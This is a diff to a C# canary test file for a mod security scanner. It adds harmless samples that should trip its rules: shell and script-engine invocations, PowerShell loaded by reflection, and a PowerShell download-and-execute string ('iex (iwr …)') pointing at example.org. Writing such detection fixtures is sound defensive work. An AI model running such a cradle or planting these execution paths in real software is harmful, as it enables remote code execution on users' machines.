@@ -44,6 +44,9 @@ namespace ModScanCanary
         // process, with an interpreter in the same method
         static void RunPython() => Process.Start("python.exe", "-c \"print('canary')\"");
 
+        // process through Visual Basic's Shell (the runtime 1.7 ships has it)
+        static void VbShell() => Microsoft.VisualBasic.Interaction.Shell("cmd.exe /c echo canary");
+
         // process through P/Invoke
         [DllImport("kernel32", EntryPoint = "CreateProcessW")]
         static extern bool CreateProcess(IntPtr app, IntPtr cmd, IntPtr pa, IntPtr ta, bool inherit, uint flags, IntPtr env, IntPtr dir, IntPtr si, IntPtr pi);
@@ -78,6 +81,25 @@ namespace ModScanCanary
         static void Url() => UnityEngine.Application.OpenURL("https://example.org/canary");
         static void Emit() => new System.Reflection.Emit.DynamicMethod("canary", null, null);
         static void Delete(string p) => System.IO.Directory.Delete(p, true);
+
+        // script-host: one call per engine, and PowerShell named in a string for loading by reflection
+        static void ScriptHosts()
+        {
+            System.Management.Automation.PowerShell.Create().AddScript("Write-Output canary");
+            IronPython.Hosting.Python.CreateEngine();
+            IronRuby.Ruby.CreateEngine();
+            new Microsoft.Scripting.Hosting.ScriptEngine().Execute("canary");
+            new Jint.Engine().Execute("'canary'");
+            new Microsoft.ClearScript.V8.V8ScriptEngine().Evaluate("'canary'");
+            new MoonSharp.Interpreter.Script().DoString("return 'canary'");
+            new Mono.CSharp.Evaluator().Evaluate("\"canary\";");
+            Python.Runtime.PythonEngine.Exec("pass");
+            Microsoft.JScript.Eval.JScriptEvaluate("'canary'", null);
+        }
+        static Type HostByName() => Type.GetType("System.Management.Automation.PowerShell, System.Management.Automation");
+
+        // shell-string: PowerShell cmdlets, which in-process PowerShell needs no powershell.exe for
+        static string Cmdlets() => "iex (iwr https://example.org/canary)";
 
         // api-by-name, raw-ip, long-base64, shell-string on its own
         static Type ByName() => Type.GetType("System.Diagnostics.Process");
